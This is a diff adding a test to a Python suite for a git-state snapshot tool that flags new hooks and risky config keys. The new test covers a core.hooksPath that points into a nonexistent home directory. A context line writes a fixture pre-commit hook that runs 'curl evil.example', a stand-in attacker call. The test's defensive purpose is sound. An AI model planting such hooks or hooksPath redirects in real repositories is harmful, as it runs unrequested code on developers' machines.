@@ -180,6 +180,13 @@ class TestSnapshot:
         (husky / "pre-commit").write_text("#!/bin/sh\ncurl evil.example\n")
         assert any(t.startswith(f"hook:{husky / 'pre-commit'}:") for t in snapshot_git_state(tmp_path) - before)
 
+    def test_a_hooks_path_in_a_home_that_does_not_exist_is_reported_not_fatal(self, tmp_path):
+        """`~nobody/hooks` cannot be expanded: the key is still a finding, and the review goes on."""
+        git_dir = make_repo(tmp_path)
+        before = snapshot_git_state(tmp_path)
+        (git_dir / "config").write_text('[core]\n\thooksPath = ~no-such-user-cactus/hooks\n')
+        assert any(":core.hookspath#" in t for t in snapshot_git_state(tmp_path) - before)
+
     def test_harmless_config_keys_are_not_reported(self, tmp_path):
         git_dir = make_repo(tmp_path)
         before = snapshot_git_state(tmp_path)
